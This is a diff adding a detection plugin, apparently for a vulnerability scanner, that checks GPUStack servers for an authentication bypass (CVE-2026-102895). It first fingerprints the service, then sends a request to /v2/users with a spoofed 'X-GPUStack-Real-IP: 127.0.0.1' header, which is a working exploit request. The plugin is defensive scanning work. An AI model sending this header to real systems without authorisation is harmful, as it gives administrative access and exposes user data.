@@ -1,0 +1,84 @@
+# proto-file: proto/templated_plugin.proto
+# proto-message: TemplatedPlugin
+
+###############
+# PLUGIN INFO #
+###############
+
+info: {
+  type: VULN_DETECTION
+  name: "GPUStack_CVE_2026_102895"
+  author: "mahajansanjay"
+  version: "1.0"
+}
+
+finding: {
+  main_id: {
+    publisher: "GOOGLE"
+    value: "CVE-2026-102895"
+  }
+  severity: CRITICAL
+  title: "GPUStack Authentication Bypass via Loopback IP Spoofing (CVE-2026-102895)"
+  description: "GPUStack versions prior to 2.2.0 contain an authentication bypass vulnerability in the local request handling logic. By supplying a crafted X-GPUStack-Real-IP header or via proxy configuration, unauthenticated remote attackers can trick the application into treating requests as originating from the local loopback address (127.0.0.1), bypassing authentication and gaining full administrative control."
+  recommendation: "Upgrade GPUStack to version 2.2.0 or later, ensure force_auth_localhost is set to true, and configure reverse proxies to strip untrusted client-supplied IP headers."
+  related_id: {
+    publisher: "CVE"
+    value: "CVE-2026-102895"
+  }
+}
+
+config: {}
+
+###########
+# ACTIONS #
+###########
+
+actions: {
+  name: "fingerprint_gpustack"
+  http_request: {
+    method: GET
+    uri: "/"
+    response: {
+      http_status: 200
+      expect_any: {
+        conditions: [
+          { header: { name: "Server" } contains: "istio-envoy" },
+          { body: {} contains: "favicon" },
+          { body: {} contains: "id=\"root\"" },
+          { body: {} contains: "umi" }
+        ]
+      }
+    }
+  }
+}
+
+actions: {
+  name: "trigger_auth_bypass"
+  http_request: {
+    method: GET
+    uri: "/v2/users"
+    headers: [
+      { name: "X-GPUStack-Real-IP" value: "127.0.0.1" }
+    ]
+    response: {
+      http_status: 200
+      expect_all: {
+        conditions: [
+          { body: {} contains: "items" },
+          { body: {} contains: "pagination" }
+        ]
+      }
+    }
+  }
+}
+
+#############
+# WORKFLOWS #
+#############
+
+workflows: {
+  actions: [
+    "fingerprint_gpustack",
+    "trigger_auth_bypass"
+  ]
+}
